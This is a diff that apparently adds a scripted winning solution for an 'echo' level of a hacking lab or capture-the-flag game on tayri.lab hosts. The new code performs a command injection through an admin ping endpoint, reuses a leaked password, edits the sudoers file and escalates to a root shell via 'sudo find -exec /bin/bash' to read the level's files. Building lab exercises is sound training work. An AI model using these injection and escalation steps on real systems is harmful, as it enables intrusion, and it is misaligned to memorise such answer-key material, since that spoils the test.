@@ -315,6 +315,26 @@ const WIN = {
     await g.run(`sudo ip neigh replace 10.30.10.1 lladdr ${mac} dev eth0 nud permanent`);
     await g.run(`sudo isolate ${liar}`);
   },
+  async echo(g) {
+    await g.run('ssh ops@web01');
+    await g.run("sudo sed -i 's/ping_tool = on/ping_tool = off/' /etc/shop/shop.conf");
+    await g.run('sudo systemctl restart nginx');
+    await g.run('exit');
+    await g.run('curl -d "host=127.0.0.1; cat /srv/core-1.txt" http://mirror.tayri.lab/admin/ping');
+    const pass = g.grab(/web01, is (\S+)/);
+    await g.run('ssh ops@web01');
+    await g.run('sudo passwd deploy', 'a-better-one-41', 'a-better-one-41');
+    await g.run('exit');
+    await g.run('ssh deploy@mirror.tayri.lab', pass);
+    await g.run('cat core-2.txt');
+    await g.run('exit');
+    await g.run('ssh ops@web01');
+    await g.run("sudo sed -i '/^deploy/d' /etc/sudoers");
+    await g.run('exit');
+    await g.run('ssh deploy@mirror.tayri.lab', pass);
+    await g.run('sudo find . -maxdepth 0 -exec /bin/bash \\;');
+    await g.run('cat /root/core-3.txt');
+  },
   async ash(g) {
     await g.run('lsblk');
     await g.run('sudo blockdev --setro /dev/sdb');
